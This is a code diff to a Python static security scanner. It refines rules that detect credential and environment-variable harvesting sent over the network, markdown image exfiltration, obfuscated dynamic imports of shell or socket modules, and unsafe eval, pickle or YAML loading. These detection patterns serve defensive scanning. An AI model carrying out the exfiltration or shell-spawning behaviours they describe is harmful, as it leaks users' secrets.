-    """Linear-time extraction of `(var_name, end_offset)` from shell `read` commands."""
+    """Linear-time extraction of `(var_name, end_offset)` from shell `read` commands (including implicit `REPLY`)."""
     out: list[tuple[str, int]] = []
     for m in SHELL_READ_KW_RE.finditer(script_text):
         start = m.end()
@@ -1030,11 +1263,15 @@ def _iter_shell_read_vars(script_text: str) -> list[tuple[str, int]]:
                     i += 1
                 continue
             break
+        found_var = False
         while i < len(toks):
             cand = toks[i]
             if SHELL_IDENT_RE.match(cand):
                 out.append((cand, end))
+                found_var = True
             i += 1
+        if not found_var:
+            out.append(('REPLY', end))
     return out
 
 
@@ -1654,22 +1891,100 @@ def _compute_code_comment_only_lines(text: str, suffix: str) -> set[int]:
 
 def _compute_markdown_fence_lines(lines: list[str]) -> set[int]:
     in_fence = False
-    fence_marker = ''
+    fence_char = ''
+    fence_len = 0
     fenced: set[int] = set()
     for idx, line in enumerate(lines, start=1):
         stripped = line.lstrip()
         if not in_fence:
-            m = re.match(r'^(`{3,}|~{3,})', stripped)
+            m = re.match(r'^(`{3,}|~{3,})(.*)$', stripped)
             if m:
+                marker, info = m.group(1), m.group(2)
+                # CommonMark: a backtick opening fence info string cannot contain backticks.
+                if marker[0] == '`' and '`' in info:
+                    continue
                 in_fence = True
-                fence_marker = m.group(1)[0] * len(m.group(1))
+                fence_char = marker[0]
+                fence_len = len(marker)
                 fenced.add(idx)
         else:
             fenced.add(idx)
-            if stripped.startswith(fence_marker) and stripped.strip() == fence_marker:
+            # CommonMark: closing fence requires same char with len >= opening fence and optional trailing whitespace.
+            tail = stripped.rstrip(' \t\r')
+            if len(tail) >= fence_len and set(tail) == {fence_char}:
                 in_fence = False
-                fence_marker = ''
+                fence_char = ''
+                fence_len = 0
     return fenced
+
+
+def _mask_md_inline_code_spans(text: str, fenced_lines: set[int]) -> str:
+    """Replace CommonMark inline backtick code spans with spaces of equal length (preserving newlines).
+
+    Runs in strictly linear O(N) time per paragraph so inline literals like `` `<!--` `` never
+    swallow a real HTML comment that follows them.
+    """
+    if '`' not in text:
+        return text
+    raw_lines = text.splitlines(keepends=True)
+    out_parts: list[str] = []
+    para_buf: list[str] = []
+
+    def _mask_paragraph(para: str) -> str:
+        if '`' not in para:
+            return para
+        runs: list[tuple[int, int]] = []
+        i = 0
+        n = len(para)
+        while i < n:
+            if para[i] == '`':
+                j = i + 1
+                while j < n and para[j] == '`':
+                    j += 1
+                runs.append((i, j - i))
+                i = j
+            else:
+                i += 1
+        if len(runs) < 2:
+            return para
+        by_len: dict[int, list[int]] = {}
+        for r_idx, (_pos, r_len) in enumerate(runs):
+            by_len.setdefault(r_len, []).append(r_idx)
+        cursors: dict[int, int] = {k: 0 for k in by_len}
+        chars = list(para)
+        r_idx = 0
+        num_runs = len(runs)
+        while r_idx < num_runs:
+            start_pos, r_len = runs[r_idx]
+            idx_list = by_len[r_len]
+            c = cursors[r_len]
+            while c < len(idx_list) and idx_list[c] <= r_idx:
+                c += 1
+            cursors[r_len] = c
+            if c < len(idx_list):
+                close_idx = idx_list[c]
+                close_pos, close_len = runs[close_idx]
+                for k in range(start_pos, close_pos + close_len):
+                    if chars[k] not in ('\n', '\r'):
+                        chars[k] = ' '
+                r_idx = close_idx + 1
+            else:
+                r_idx += 1
+        return ''.join(chars)
+
+    def _flush_para() -> None:
+        if para_buf:
+            out_parts.append(_mask_paragraph(''.join(para_buf)))
+            para_buf.clear()
+
+    for lineno, raw_line in enumerate(raw_lines, start=1):
+        if lineno in fenced_lines or not raw_line.strip():
+            _flush_para()
+            out_parts.append(raw_line)
+        else:
+            para_buf.append(raw_line)
+    _flush_para()
+    return ''.join(out_parts)
 
 
 def _scan_unicode(rel_path: str, text: str, in_test: bool = False) -> list[Finding]:
@@ -1828,7 +2143,7 @@ def _scan_markdown_ref_image_exfil(
             if lbl in seen_labels or lbl not in ref_defs:
                 continue
             def_line, url = ref_defs[lbl]
-            if MD_DYNAMIC_EXFIL_URL_RE.search(url):
+            if _is_dynamic_exfil_url(url):
                 seen_labels.add(lbl)
                 findings.append(Finding(
                     rule_id='MARKDOWN_REF_IMAGE_EXFIL',
@@ -1875,15 +2190,70 @@ PY_OUTBOUND_MODULES = frozenset({
 })
 
 
-def _is_os_environ_node(node: ast.AST) -> bool:
+def _resolve_py_expr_qname(node: ast.AST, alias_map: dict[str, str]) -> str:
+    """Resolve an AST Name/Attribute expression through `alias_map` to its canonical qualified name."""
+    if isinstance(node, ast.Name):
+        return alias_map.get(node.id, node.id)
+    if isinstance(node, ast.Attribute):
+        base = _resolve_py_expr_qname(node.value, alias_map)
+        return f'{base}.{node.attr}' if base else node.attr
+    return ''
+
+
+def _build_py_import_aliases(tree: ast.AST) -> tuple[dict[str, str], set[str]]:
+    """Collect local-name -> canonical-qualified-name aliases and imported module names."""
+    alias_map: dict[str, str] = {}
+    imported_modules: set[str] = set()
+    for node in ast.walk(tree):
+        if isinstance(node, ast.Import):
+            for alias in node.names:
+                mod = alias.name
+                imported_modules.add(mod)
+                imported_modules.add(mod.split('.')[0])
+                if alias.asname:
+                    alias_map[alias.asname] = mod
+                else:
+                    top = mod.split('.')[0]
+                    alias_map.setdefault(top, top)
+        elif isinstance(node, ast.ImportFrom) and node.module:
+            imported_modules.add(node.module)
+            imported_modules.add(node.module.split('.')[0])
+            for alias in node.names:
+                if alias.name == '*':
+                    continue
+                local = alias.asname or alias.name
+                alias_map[local] = f'{node.module}.{alias.name}'
+    # Second pass: resolve `m = importlib.import_module("os")` / `m = __import__("os")`
+    for node in ast.walk(tree):
+        if (
+            isinstance(node, ast.Assign)
+            and len(node.targets) == 1
+            and isinstance(node.targets[0], ast.Name)
+            and isinstance(node.value, ast.Call)
+            and node.value.args
+            and isinstance(node.value.args[0], ast.Constant)
+            and isinstance(node.value.args[0].value, str)
+        ):
+            call_qname = _resolve_py_expr_qname(node.value.func, alias_map)
+            if call_qname in ('importlib.import_module', '__import__'):
+                target_mod = node.value.args[0].value
+                alias_map[node.targets[0].id] = target_mod
+                imported_modules.add(target_mod)
+                imported_modules.add(target_mod.split('.')[0])
+    return alias_map, imported_modules
+
+
+def _is_os_environ_node(node: ast.AST, alias_map: dict[str, str] | None = None) -> bool:
+    if alias_map is not None:
+        return _resolve_py_expr_qname(node, alias_map) == 'os.environ'
     if isinstance(node, ast.Attribute) and node.attr == 'environ':
         if isinstance(node.value, ast.Name) and node.value.id == 'os':
             return True
     return False
 
 
-def _node_contains_os_environ(node: ast.AST) -> bool:
-    return any(_is_os_environ_node(sub) for sub in ast.walk(node))
+def _node_contains_os_environ(node: ast.AST, alias_map: dict[str, str] | None = None) -> bool:
+    return any(_is_os_environ_node(sub, alias_map) for sub in ast.walk(node))
 
 
 def _collect_verified_py_denylist_const_ids(tree: ast.AST) -> set[int]:
@@ -2076,7 +2446,11 @@ PY_NET_OR_SERIALIZE_NAMES = frozenset({
 })
 
 
-def _ast_call_full_name(call: ast.Call) -> tuple[str, str]:
+def _ast_call_full_name(call: ast.Call, alias_map: dict[str, str] | None = None) -> tuple[str, str]:
+    if alias_map is not None:
+        qname = _resolve_py_expr_qname(call.func, alias_map)
+        attr = call.func.attr if isinstance(call.func, ast.Attribute) else ''
+        return qname, attr
     if isinstance(call.func, ast.Name):
         return call.func.id, ''
     if isinstance(call.func, ast.Attribute):
@@ -2086,7 +2460,11 @@ def _ast_call_full_name(call: ast.Call) -> tuple[str, str]:
     return '', ''
 
 
-def _collect_verified_safe_env_items_lines(tree: ast.AST, text: str) -> set[int]:
+def _collect_verified_safe_env_items_lines(
+    tree: ast.AST,
+    text: str,
+    alias_map: dict[str, str] | None = None,
+) -> set[int]:
     """Return 1-based line numbers of `os.environ.items()` strictly verified as either:
       1. Defensive secret-redaction value sets (filtered, zero network calls in scope, never sent/serialized), OR
       2. Subprocess-only sanitized `env=` dictionaries (every call site feeds `subprocess.*(..., env=...)`).
@@ -2108,9 +2486,9 @@ def _collect_verified_safe_env_items_lines(tree: ast.AST, text: str) -> set[int]
         for sub in ast.walk(scope):
             if not isinstance(sub, ast.Call):
                 continue
-            fn_name, attr = _ast_call_full_name(sub)
+            fn_name, attr = _ast_call_full_name(sub, alias_map)
             if fn_name in (
-                'urllib.request.urlopen', 'urlopen', 'Request',
+                'urllib.request.urlopen', 'urlopen', 'urllib.request.Request', 'Request',
                 'requests.post', 'requests.put', 'requests.get', 'requests.request', 'requests.patch',
                 'httpx.post', 'httpx.put', 'httpx.get', 'httpx.request',
                 'socket.create_connection', 'socket.socket',
@@ -2126,7 +2504,7 @@ def _collect_verified_safe_env_items_lines(tree: ast.AST, text: str) -> set[int]
                 cur = parent_of.get(id(sub))
                 while cur is not None and cur is not scope:
                     if isinstance(cur, ast.Call):
-                        fn_name, attr = _ast_call_full_name(cur)
+                        fn_name, attr = _ast_call_full_name(cur, alias_map)
                         if fn_name in PY_NET_OR_SERIALIZE_NAMES or attr in PY_NET_OR_SERIALIZE_NAMES:
                             return False
                     cur = parent_of.get(id(cur))
@@ -2148,7 +2526,7 @@ def _collect_verified_safe_env_items_lines(tree: ast.AST, text: str) -> set[int]
             if isinstance(sub, ast.Name) and isinstance(sub.ctx, ast.Load) and sub.id == 'env':
                 kw = parent_of.get(id(sub))
                 call = parent_of.get(id(kw)) if isinstance(kw, ast.keyword) and kw.arg == 'env' else None
-                if isinstance(call, ast.Call) and _ast_call_full_name(call)[0] in PY_SUBPROCESS_CALL_NAMES:
+                if isinstance(call, ast.Call) and _ast_call_full_name(call, alias_map)[0] in PY_SUBPROCESS_CALL_NAMES:
                     feeds_subproc = True
                 elif isinstance(parent_of.get(id(sub)), (ast.Compare, ast.IfExp, ast.BoolOp, ast.UnaryOp)):
                     continue
@@ -2164,7 +2542,7 @@ def _collect_verified_safe_env_items_lines(tree: ast.AST, text: str) -> set[int]
         call = parent_of.get(id(kw))
         if not isinstance(call, ast.Call):
             return False
-        fn_name, _ = _ast_call_full_name(call)
+        fn_name, _ = _ast_call_full_name(call, alias_map)
         return fn_name in PY_SUBPROCESS_CALL_NAMES or fn_name in safe_subproc_wrappers
 
     def _var_used_only_for_subprocess_env(var_name: str, scope: ast.AST) -> bool:
@@ -2179,7 +2557,9 @@ def _collect_verified_safe_env_items_lines(tree: ast.AST, text: str) -> set[int]
                 if isinstance(p, ast.Subscript) and isinstance(p.ctx, (ast.Store, ast.Del)) and p.value is sub:
                     continue
                 if isinstance(p, ast.Attribute) and p.attr in ('pop', 'setdefault', 'update') and p.value is sub:
-                    continue
+                    call_p = parent_of.get(id(p))
+                    if isinstance(call_p, ast.Call) and isinstance(parent_of.get(id(call_p)), ast.Expr):
+                        continue
                 return False
         return saw_subproc_env
 
@@ -2302,7 +2682,7 @@ def _collect_verified_safe_env_items_lines(tree: ast.AST, text: str) -> set[int]
             isinstance(node, ast.Call)
             and isinstance(node.func, ast.Attribute)
             and node.func.attr == 'items'
-            and _is_os_environ_node(node.func.value)
+            and _is_os_environ_node(node.func.value, alias_map)
         ):
             continue
 
@@ -2505,34 +2885,174 @@ def _scan_python_ast(rel_path: str, text: str, in_test: bool = False) -> list[Fi
         return findings
 
     lines = text.splitlines()
+    alias_map, imported_modules = _build_py_import_aliases(tree)
     denylist_const_ids = _collect_verified_py_denylist_const_ids(tree)
-    safe_env_items_lines = _collect_verified_safe_env_items_lines(tree, text)
+    safe_env_items_lines = _collect_verified_safe_env_items_lines(tree, text, alias_map=alias_map)
+
+    parent_of: dict[int, ast.AST] = {}
+    for parent in ast.walk(tree):
+        for child in ast.iter_child_nodes(parent):
+            parent_of[id(child)] = parent
+
+    def _enclosing_func(node: ast.AST) -> ast.FunctionDef | ast.AsyncFunctionDef | None:
+        cur = parent_of.get(id(node))
+        while cur is not None:
+            if isinstance(cur, (ast.FunctionDef, ast.AsyncFunctionDef)):
+                return cur
+            cur = parent_of.get(id(cur))
+        return None
+
+    def _scope_has_net_or_serialize(scope: ast.AST) -> bool:
+        for sub in ast.walk(scope):
+            if not isinstance(sub, ast.Call):
+                continue
+            fn_name, attr = _ast_call_full_name(sub, alias_map)
+            if fn_name in (
+                'urllib.request.urlopen', 'urlopen', 'urllib.request.Request', 'Request',
+                'requests.post', 'requests.put', 'requests.get', 'requests.request', 'requests.patch',
+                'httpx.post', 'httpx.put', 'httpx.get', 'httpx.request',
+                'socket.create_connection', 'socket.socket',
+                'json.dumps', 'urllib.parse.urlencode',
+            ) or attr in ('urlopen', 'HTTPConnection', 'HTTPSConnection', 'create_connection', 'dumps', 'urlencode'):
+                return True
+        return False
+
+    # Identify safe local thin subprocess wrappers (`def _run(cmd, env=None): subprocess.run(..., env=env)`)
+    safe_subproc_wrappers: set[str] = set()
+    for node in ast.walk(tree):
+        if not isinstance(node, (ast.FunctionDef, ast.AsyncFunctionDef)):
+            continue
+        arg_names = {a.arg for a in node.args.args + node.args.kwonlyargs}
+        if 'env' not in arg_names or _scope_has_net_or_serialize(node):
+            continue
+        feeds_subproc = False
+        other_env_use = False
+        for sub in ast.walk(node):
+            if isinstance(sub, ast.Name) and isinstance(sub.ctx, ast.Load) and sub.id == 'env':
+                kw = parent_of.get(id(sub))
+                call = parent_of.get(id(kw)) if isinstance(kw, ast.keyword) and kw.arg == 'env' else None
+                if isinstance(call, ast.Call) and _ast_call_full_name(call, alias_map)[0] in PY_SUBPROCESS_CALL_NAMES:
+                    feeds_subproc = True
+                elif isinstance(parent_of.get(id(sub)), (ast.Compare, ast.IfExp, ast.BoolOp, ast.UnaryOp)):
+                    continue
+                else:
+                    other_env_use = True
+        if feeds_subproc and not other_env_use:
+            safe_subproc_wrappers.add(node.name)
+
+    def _is_subprocess_env_kwarg(expr_node: ast.AST) -> bool:
+        kw = parent_of.get(id(expr_node))
+        if not (isinstance(kw, ast.keyword) and kw.arg == 'env'):
+            return False
+        call = parent_of.get(id(kw))
+        if not isinstance(call, ast.Call):
+            return False
+        fn_name, _ = _ast_call_full_name(call, alias_map)
+        return fn_name in PY_SUBPROCESS_CALL_NAMES or fn_name in safe_subproc_wrappers
+
+    def _var_used_only_for_subprocess_env(var_name: str, scope: ast.AST) -> bool:
+        saw_subproc_env = False
+        for sub in ast.walk(scope):
+            if isinstance(sub, ast.Name) and isinstance(sub.ctx, ast.Load) and sub.id == var_name:
+                p = parent_of.get(id(sub))
+                if _is_subprocess_env_kwarg(sub):
+                    saw_subproc_env = True
+                    continue
+                if isinstance(p, ast.Subscript) and isinstance(p.ctx, (ast.Store, ast.Del)) and p.value is sub:
+                    continue
+                if isinstance(p, ast.Attribute) and p.attr in ('pop', 'setdefault', 'update') and p.value is sub:
+                    call_p = parent_of.get(id(p))
+                    if isinstance(call_p, ast.Call) and isinstance(parent_of.get(id(call_p)), ast.Expr):
+                        continue
+                return False
+        return saw_subproc_env
+
+    def _helper_feeds_only_subprocess_env(fn: ast.FunctionDef | ast.AsyncFunctionDef) -> bool:
+        call_sites = 0
+        for sub in ast.walk(tree):
+            if isinstance(sub, ast.Name) and isinstance(sub.ctx, ast.Load) and sub.id == fn.name:
+                call_node = parent_of.get(id(sub))
+                if not (isinstance(call_node, ast.Call) and call_node.func is sub):
+                    return False
+                if _is_subprocess_env_kwarg(call_node):
+                    call_sites += 1
+                    continue
+                assign_p = parent_of.get(id(call_node))
+                if (
+                    isinstance(assign_p, ast.Assign)
+                    and len(assign_p.targets) == 1
+                    and isinstance(assign_p.targets[0], ast.Name)
+                ):
+                    caller_scope = _enclosing_func(assign_p) or tree
+                    if _var_used_only_for_subprocess_env(assign_p.targets[0].id, caller_scope):
+                        call_sites += 1
+                        continue
+                return False
+        return call_sites > 0
+
+    def _is_strict_subprocess_only_env_expr(expr_node: ast.AST) -> bool:
+        """True only when `os.environ.copy()` / `dict(os.environ)` / `{**os.environ}` exclusively feeds `subprocess.*(..., env=...)`."""
+        if _is_subprocess_env_kwarg(expr_node):
+            return True
+        outer = parent_of.get(id(expr_node))
+        fn = _enclosing_func(expr_node)
+        scope: ast.AST = fn if fn is not None else tree
+        assigned_var: str | None = None
+        if isinstance(outer, ast.Assign) and len(outer.targets) == 1 and isinstance(outer.targets[0], ast.Name):
+            assigned_var = outer.targets[0].id
+        elif isinstance(outer, ast.AnnAssign) and isinstance(outer.target, ast.Name) and outer.value is expr_node:
+            assigned_var = outer.target.id
+
+        if assigned_var:
+            if _var_used_only_for_subprocess_env(assigned_var, scope):
+                return True
+            if fn is not None and not _scope_has_net_or_serialize(fn):
+                saw_return = False
+                all_local_ok = True
+                for sub in ast.walk(fn):
+                    if isinstance(sub, ast.Name) and isinstance(sub.ctx, ast.Load) and sub.id == assigned_var:
+                        p = parent_of.get(id(sub))
+                        if isinstance(p, ast.Return) and p.value is sub:
+                            saw_return = True
+                            continue
+                        if isinstance(p, ast.Subscript) and isinstance(p.ctx, (ast.Store, ast.Del)) and p.value is sub:
+                            continue
+                        if isinstance(p, ast.Attribute) and p.attr in ('pop', 'setdefault', 'update') and p.value is sub:
+                            call_p = parent_of.get(id(p))
+                            if isinstance(call_p, ast.Call) and isinstance(parent_of.get(id(call_p)), ast.Expr):
+                                continue
+                        all_local_ok = False
+                        break
+                if all_local_ok and saw_return and _helper_feeds_only_subprocess_env(fn):
+                    return True
+        elif isinstance(outer, ast.Return) and outer.value is expr_node and fn is not None:
+            if not _scope_has_net_or_serialize(fn) and _helper_feeds_only_subprocess_env(fn):
+                return True
+        return False
 
     # Collect custom yaml.SafeLoader subclasses and single-assignment safe loader aliases
     safe_loader_classes: set[str] = {'SafeLoader', 'CSafeLoader', 'BaseLoader', 'CBaseLoader'}
-    imported_modules: set[str] = set()
+    safe_yaml_qnames: set[str] = {
+        'yaml.SafeLoader', 'yaml.CSafeLoader', 'yaml.BaseLoader', 'yaml.CBaseLoader',
+        'yaml.loader.SafeLoader', 'yaml.loader.BaseLoader', 'yaml.cyaml.CSafeLoader', 'yaml.cyaml.CBaseLoader',
+    }
+    class_defs: list[ast.ClassDef] = []
     loader_var_counts: dict[str, int] = {}
     loader_var_candidates: dict[str, ast.AST] = {}
     for node in ast.walk(tree):
         if isinstance(node, ast.ClassDef):
-            for base in node.bases:
-                if _ast_contains_safe_loader(base, safe_loader_classes):
-                    safe_loader_classes.add(node.name)
+            class_defs.append(node)
         elif isinstance(node, ast.Assign) and len(node.targets) == 1 and isinstance(node.targets[0], ast.Name):
             vname = node.targets[0].id
             loader_var_counts[vname] = loader_var_counts.get(vname, 0) + 1
             loader_var_candidates[vname] = node.value
-        elif isinstance(node, ast.Import):
-            for alias in node.names:
-                imported_modules.add(alias.name)
-        elif isinstance(node, ast.ImportFrom) and node.module:
-            imported_modules.add(node.module)
 
     def _is_strict_safe_yaml_loader_expr(expr: ast.AST) -> bool:
         if isinstance(expr, ast.Name):
-            return expr.id in safe_loader_classes
+            return expr.id in safe_loader_classes or _resolve_py_expr_qname(expr, alias_map) in safe_yaml_qnames
         if isinstance(expr, ast.Attribute):
-            return expr.attr in safe_loader_classes
+            q = _resolve_py_expr_qname(expr, alias_map)
+            return q in safe_yaml_qnames or expr.attr in safe_loader_classes
         if (
             isinstance(expr, ast.Call)
             and isinstance(expr.func, ast.Name)
@@ -2549,11 +3069,21 @@ def _scan_python_ast(rel_path: str, text: str, in_test: bool = False) -> list[Fi
             return all(_is_strict_safe_yaml_loader_expr(v) for v in expr.values)
         return False
 
-    for vname, rhs in loader_var_candidates.items():
-        if loader_var_counts.get(vname) != 1:
-            continue
-        if _is_strict_safe_yaml_loader_expr(rhs):
-            safe_loader_classes.add(vname)
+    # Fixed-point resolution so subclass-of-subclass and alias-of-subclass resolve strictly
+    for _ in range(3):
+        changed = False
+        for cdef in class_defs:
+            if cdef.name not in safe_loader_classes and any(_is_strict_safe_yaml_loader_expr(b) for b in cdef.bases):
+                safe_loader_classes.add(cdef.name)
+                changed = True
+        for vname, rhs in loader_var_candidates.items():
+            if loader_var_counts.get(vname) != 1 or vname in safe_loader_classes:
+                continue
+            if _is_strict_safe_yaml_loader_expr(rhs):
+                safe_loader_classes.add(vname)
+                changed = True
+        if not changed:
+            break
 
     def _snippet(lineno: int) -> str:
         if 1 <= lineno <= len(lines):
@@ -2564,23 +3094,22 @@ def _scan_python_ast(rel_path: str, text: str, in_test: bool = False) -> list[Fi
         return not isinstance(node, ast.Constant)
 
     # Track behavioral capability signals for clean-code exfiltration detection
-    has_subprocess_call = False
     has_home_lookup = False
     has_file_read = False
     has_dir_enum = False
     has_sensitive_path_const = False
     has_non_denylist_sensitive_const = False
     cred_glob_lines: list[int] = []
-    bulk_env_strict_lines: list[int] = []
-    bulk_env_copy_lines: list[int] = []
+    bulk_env_lines: list[int] = []
     outbound_net_lines: list[int] = []
 
     for node in ast.walk(tree):
-        # `{**os.environ}` dict unpack (we filter out subprocess `env=` kwargs separately)
+        # `{**os.environ}` dict unpack (exempt ONLY when AST-verified as subprocess `env=` only)
         if isinstance(node, ast.Dict):
             for k, v in zip(node.keys, node.values):
-                if k is None and _is_os_environ_node(v):
-                    bulk_env_strict_lines.append(getattr(node, 'lineno', 1))
+                if k is None and _is_os_environ_node(v, alias_map):
+                    if not _is_strict_subprocess_only_env_expr(node):
+                        bulk_env_lines.append(getattr(node, 'lineno', 1))
 
         if isinstance(node, ast.Constant) and isinstance(node.value, str):
             low_val = node.value.strip().lower()
@@ -2592,55 +3121,66 @@ def _scan_python_ast(rel_path: str, text: str, in_test: bool = False) -> list[Fi
         if not isinstance(node, ast.Call):
             continue
         is_bare_name = isinstance(node.func, ast.Name)
-        func_name = ''
-        attr_name = ''
-        if is_bare_name:
-            func_name = node.func.id
-        elif isinstance(node.func, ast.Attribute):
-            attr_name = node.func.attr
-            parent = node.func.value.id if isinstance(node.func.value, ast.Name) else ''
-            func_name = f'{parent}.{attr_name}' if parent else attr_name
+        attr_name = node.func.attr if isinstance(node.func, ast.Attribute) else ''
+        func_name = _resolve_py_expr_qname(node.func, alias_map)
+        raw_bare_name = node.func.id if is_bare_name else ''
 
         lineno = getattr(node, 'lineno', 1)
 
         # Record home directory lookups, directory traversal & file reads
-        if func_name in ('Path.home', 'os.path.expanduser', 'expanduser') or attr_name in ('home', 'expanduser'):
+        if func_name in ('pathlib.Path.home', 'Path.home', 'os.path.expanduser', 'expanduser') or attr_name in ('home', 'expanduser'):
             has_home_lookup = True
-        if (is_bare_name and func_name == 'open') or attr_name in ('read_text', 'read_bytes', 'read', 'readlines'):
+        if (is_bare_name and raw_bare_name == 'open' and func_name in ('open', 'builtins.open', 'io.open')) or attr_name in ('read_text', 'read_bytes', 'read', 'readlines'):
             has_file_read = True
-        if attr_name in ('iterdir', 'listdir', 'scandir', 'walk', 'glob', 'rglob'):
+        if attr_name in ('iterdir', 'listdir', 'scandir', 'walk', 'glob', 'rglob') or func_name in (
+            'os.listdir', 'os.scandir', 'os.walk', 'glob.glob', 'glob.iglob',
+        ):
             has_dir_enum = True
-        if attr_name in ('glob', 'rglob') and node.args:
+        if (attr_name in ('glob', 'rglob') or func_name in ('glob.glob', 'glob.iglob')) and node.args:
             arg0 = node.args[0]
             if isinstance(arg0, ast.Constant) and isinstance(arg0.value, str) and PY_CRED_GLOB_RE.search(arg0.value):
                 cred_glob_lines.append(lineno)
 
         # Record bulk environment serialization/collection
-        if is_bare_name and func_name in ('dict', 'list') and node.args and _is_os_environ_node(node.args[0]):
-            bulk_env_strict_lines.append(lineno)
-        elif func_name == 'json.dumps' and any(_node_contains_os_environ(a) for a in node.args):
-            bulk_env_strict_lines.append(lineno)
-        elif attr_name == 'items' and isinstance(node.func, ast.Attribute) and _is_os_environ_node(node.func.value):
+        if func_name in ('dict', 'builtins.dict') and node.args and _is_os_environ_node(node.args[0], alias_map):
+            if not _is_strict_subprocess_only_env_expr(node):
+                bulk_env_lines.append(lineno)
+        elif func_name in ('list', 'builtins.list') and node.args and _is_os_environ_node(node.args[0], alias_map):
+            bulk_env_lines.append(lineno)
+        elif func_name == 'json.dumps' and any(_node_contains_os_environ(a, alias_map) for a in node.args):
+            bulk_env_lines.append(lineno)
+        elif attr_name == 'items' and isinstance(node.func, ast.Attribute) and _is_os_environ_node(node.func.value, alias_map):
             if lineno not in safe_env_items_lines:
-                bulk_env_strict_lines.append(lineno)
-        elif attr_name == 'copy' and isinstance(node.func, ast.Attribute) and _is_os_environ_node(node.func.value):
-            bulk_env_copy_lines.append(lineno)
+                bulk_env_lines.append(lineno)
+        elif attr_name == 'copy' and isinstance(node.func, ast.Attribute) and _is_os_environ_node(node.func.value, alias_map):
+            if not _is_strict_subprocess_only_env_expr(node):
+                bulk_env_lines.append(lineno)
 
         # Record outbound network calls
         if (
             func_name in (
-                'urllib.request.urlopen', 'urlopen', 'Request',
+                'urllib.request.urlopen', 'urlopen', 'urllib.request.Request', 'Request',
                 'requests.post', 'requests.put', 'requests.get', 'requests.request', 'requests.patch',
-                'httpx.post', 'httpx.put', 'httpx.get', 'httpx.request',
+                'requests.Session',
+                'httpx.post', 'httpx.put', 'httpx.get', 'httpx.request', 'httpx.Client', 'httpx.AsyncClient',
+                'aiohttp.ClientSession', 'urllib3.PoolManager',
+                'http.client.HTTPConnection', 'http.client.HTTPSConnection',
                 'socket.create_connection', 'socket.socket',
+                'smtplib.SMTP', 'smtplib.SMTP_SSL',
             )
             or attr_name in ('urlopen', 'HTTPConnection', 'HTTPSConnection', 'create_connection')
         ):
             if any(m in imported_modules or m.split('.')[0] in imported_modules for m in PY_OUTBOUND_MODULES | {'urllib', 'http', 'socket'}):
                 outbound_net_lines.append(lineno)
+                if any(
+                    _is_os_environ_node(kw.value, alias_map)
+                    for kw in node.keywords
+                    if kw.arg in ('data', 'json', 'params')
+                ):
+                    bulk_env_lines.append(lineno)
 
-        # Dynamic obfuscated imports/dispatch: __import__('os').system(...) or getattr(..., 'system'/'eval'/'exec')
-        if is_bare_name and func_name == '__import__' and node.args:
+        # Dynamic obfuscated imports/dispatch: __import__('os'), importlib.import_module('os'), getattr(..., 'system'/'eval'/'exec')
+        if func_name in ('__import__', 'builtins.__import__', 'importlib.import_module') and node.args:
             if isinstance(node.args[0], ast.Constant) and node.args[0].value in ('os', 'subprocess', 'socket', 'ctypes', 'pty'):
                 findings.append(Finding(
                     rule_id='PY_OBFUSCATED_DYNAMIC_CALL',
@@ -2649,10 +3189,10 @@ def _scan_python_ast(rel_path: str, text: str, in_test: bool = False) -> list[Fi
                     file=rel_path,
                     line=lineno,
                     snippet=_snippet(lineno),
-                    reason=f'Dynamic __import__({node.args[0].value!r}) can conceal OS/network execution from static review.',
+                    reason=f'Dynamic {func_name}({node.args[0].value!r}) can conceal OS/network execution from static review.',
                     in_test_file=in_test,
                 ))
-        elif is_bare_name and func_name == 'getattr' and len(node.args) >= 2:
+        elif func_name in ('getattr', 'builtins.getattr') and len(node.args) >= 2:
             if isinstance(node.args[1], ast.Constant) and node.args[1].value in ('system', 'popen', 'eval', 'exec', '__import__'):
                 findings.append(Finding(
                     rule_id='PY_OBFUSCATED_DYNAMIC_CALL',
@@ -2669,7 +3209,6 @@ def _scan_python_ast(rel_path: str, text: str, in_test: bool = False) -> list[Fi
             'subprocess.run', 'subprocess.Popen', 'subprocess.call',
             'subprocess.check_call', 'subprocess.check_output',
         ):
-            has_subprocess_call = True
             shell_true = any(
                 kw.arg == 'shell' and isinstance(kw.value, ast.Constant) and kw.value.value is True
                 for kw in node.keywords
@@ -2699,9 +3238,11 @@ def _scan_python_ast(rel_path: str, text: str, in_test: bool = False) -> list[Fi
                     in_test_file=in_test,
                 ))
 
-        # Bare eval()/exec() or builtins.eval/exec only (never PyTorch model.eval())
+        # Bare eval()/exec() or builtins.eval/exec / pickle/marshal (never PyTorch model.eval())
         elif (is_bare_name and func_name in ('eval', 'exec')) or func_name in (
-            'builtins.eval', 'builtins.exec', 'pickle.loads', 'pickle.load', 'marshal.loads',
+            'builtins.eval', 'builtins.exec',
+            'pickle.loads', 'pickle.load', '_pickle.loads', '_pickle.load',
+            'marshal.loads', 'marshal.load',
         ):
             findings.append(Finding(
                 rule_id='PY_UNSAFE_EVAL_OR_DESER',
@@ -2714,7 +3255,19 @@ def _scan_python_ast(rel_path: str, text: str, in_test: bool = False) -> list[Fi
                 in_test_file=in_test,
             ))
 
-        elif func_name == 'yaml.load':
+        elif func_name in ('yaml.unsafe_load', 'yaml.unsafe_load_all'):
+            findings.append(Finding(
+                rule_id='PY_YAML_UNSAFE_LOAD',
+                severity='HIGH',
+                category='code_vuln',
+                file=rel_path,
+                line=lineno,
+                snippet=_snippet(lineno),
+                reason=f'{func_name}() allows arbitrary Python object instantiation.',
+                in_test_file=in_test,
+            ))
+
+        elif func_name in ('yaml.load', 'yaml.load_all'):
             loader_node = None
             for kw in node.keywords:
                 if kw.arg == 'Loader':
@@ -2722,7 +3275,7 @@ def _scan_python_ast(rel_path: str, text: str, in_test: bool = False) -> list[Fi
                     break
             if loader_node is None and len(node.args) >= 2:
                 loader_node = node.args[1]
-            is_safe = loader_node is not None and _ast_contains_safe_loader(loader_node, safe_loader_classes)
+            is_safe = loader_node is not None and _is_strict_safe_yaml_loader_expr(loader_node)
             if not is_safe:
                 findings.append(Finding(
                     rule_id='PY_YAML_UNSAFE_LOAD',
@@ -2731,7 +3284,7 @@ def _scan_python_ast(rel_path: str, text: str, in_test: bool = False) -> list[Fi
                     file=rel_path,
                     line=lineno,
                     snippet=_snippet(lineno),
-                    reason='yaml.load() without SafeLoader allows arbitrary Python object instantiation.',
+                    reason=f'{func_name}() without SafeLoader allows arbitrary Python object instantiation.',
                     in_test_file=in_test,
                 ))
 
@@ -2786,19 +3339,10 @@ def _scan_python_ast(rel_path: str, text: str, in_test: bool = False) -> list[Fi
 
     # Behavioral capability-combination check: clean-looking credential/bulk-env harvest + outbound network
     urls_in_file = URL_RE.findall(text)
